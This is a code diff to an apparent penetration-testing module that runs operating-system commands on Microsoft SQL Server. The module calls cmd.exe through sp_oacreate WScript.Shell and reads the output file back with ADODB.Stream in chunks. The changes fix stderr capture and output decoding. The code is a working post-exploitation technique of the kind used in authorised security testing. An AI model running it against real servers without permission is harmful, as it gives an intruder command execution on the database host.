@@ -50,7 +50,7 @@ class OLEEXEC:
             self.run_query(f"""
             DECLARE @shell INT;
             EXEC sp_oacreate 'WScript.Shell', @shell OUT;
-            EXEC sp_oamethod @shell, 'Run', NULL, 'cmd.exe /c "{escaped_command}" > {escaped_output}', 0, 1;
+            EXEC sp_oamethod @shell, 'Run', NULL, 'cmd.exe /c "({escaped_command}) > "{escaped_output}" 2>&1"', 0, 1;
             EXEC sp_oadestroy @shell;
             """, "Error running command via OLE automation")
 
@@ -64,38 +64,40 @@ class OLEEXEC:
         return output
 
     def read_output(self, escaped_output):
+        # Read the file as raw bytes in the target's OEM codepage; decoding is left to mssql.clean_output (--codec)
         raw = self.run_query(f"""
-        DECLARE @fso INT, @file INT, @rc INT, @line VARCHAR(8000), @result VARCHAR(MAX), @eof INT;
-        SET @result = '';
+        DECLARE @stream INT, @rc INT, @chunk VARBINARY(8000), @result VARBINARY(MAX);
 
-        EXEC sp_OACreate 'Scripting.FileSystemObject', @fso OUT;
-        EXEC @rc = sp_OAMethod @fso, 'OpenTextFile', @file OUT, '{escaped_output}', 1;
+        EXEC sp_OACreate 'ADODB.Stream', @stream OUT;
+        EXEC sp_OASetProperty @stream, 'Type', 1;
+        EXEC sp_OAMethod @stream, 'Open';
+        EXEC @rc = sp_OAMethod @stream, 'LoadFromFile', NULL, '{escaped_output}';
 
+        -- sp_OA output params top out at 8000 bytes, so read in blocks and accumulate
         IF @rc = 0
         BEGIN
+            SET @result = 0x;
+            EXEC sp_OASetProperty @stream, 'Position', 0;
             WHILE 1 = 1
             BEGIN
-                SET @eof = NULL;
-                EXEC sp_OAGetProperty @file, 'AtEndOfStream', @eof OUT;
-                IF @eof IS NULL OR @eof = 1 BREAK;
-                EXEC sp_OAMethod @file, 'ReadLine', @line OUT;
-                SET @result = @result + ISNULL(@line, '') + CHAR(10);
+                SET @chunk = NULL;
+                EXEC sp_OAMethod @stream, 'Read', @chunk OUT, 8000;
+                IF @chunk IS NULL OR DATALENGTH(@chunk) = 0 BREAK;
+                SET @result = @result + @chunk;
             END;
-            EXEC sp_OAMethod @file, 'Close', NULL;
-            EXEC sp_OADestroy @file;
         END;
 
-        EXEC sp_OADestroy @fso;
+        EXEC sp_OAMethod @stream, 'Close';
+        EXEC sp_OADestroy @stream;
         SELECT @result;
         """, "Error reading command output")
 
         self.logger.debug(f"Raw results from query: {raw}")
         if raw and raw[0]:
             val = next(iter(raw[0].values()))
-            if isinstance(val, bytes):
-                return val.decode("cp850").strip()
             if val is not None:
-                return str(val).strip()
+                # impacket returns VARBINARY as a hex string; mssql.clean_output decodes the bytes with --codec
+                return bytes.fromhex(val) if isinstance(val, str) else val
         return ""
 
     def cleanup(self):
